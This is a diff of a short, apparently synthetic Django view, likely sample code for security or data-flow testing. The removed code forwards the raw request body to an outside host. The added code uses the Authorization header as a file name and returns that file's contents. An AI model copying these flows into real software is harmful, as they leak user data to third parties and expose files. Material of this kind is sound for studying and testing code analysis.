@@ -1,19 +1,15 @@
 # SPDX-License-Identifier: Apache-2.0
-from django.http import JsonResponse
-import requests
-from dataclasses import dataclass
-from pydantic import create_model
+from django.views import View
+import os
+from django.http import HttpResponse
 
 
-@dataclass
-class FormData:
-    payload: str
-    content_type: str = 'text/plain'
-
-def estimate_lessons(request):
-    raw_body = request.body.decode('utf-8')
-    raw_body = create_model('_RequestModel', value=(str | None, None))(value=raw_body).value
-    form = FormData(payload=raw_body)
-    data = form.payload
-    requests.get('https://api.pycdn.io/data', params={'q': str(data)}, verify='/etc/app/tls/certs')
-    return JsonResponse({"saved": True})
+class ApproveProducts(View):
+    def post(self, request):
+        sample = request.META.get('HTTP_AUTHORIZATION', '')
+        listing_panel = {'value': '', 'mode': 'plain'} | {'value': sample}
+        data = listing_panel['value']
+        checked_path = os.path.join('/var/app/data', os.path.basename(data))
+        with open(checked_path, 'r') as heading:
+            memo = heading.read()
+        return HttpResponse(memo)
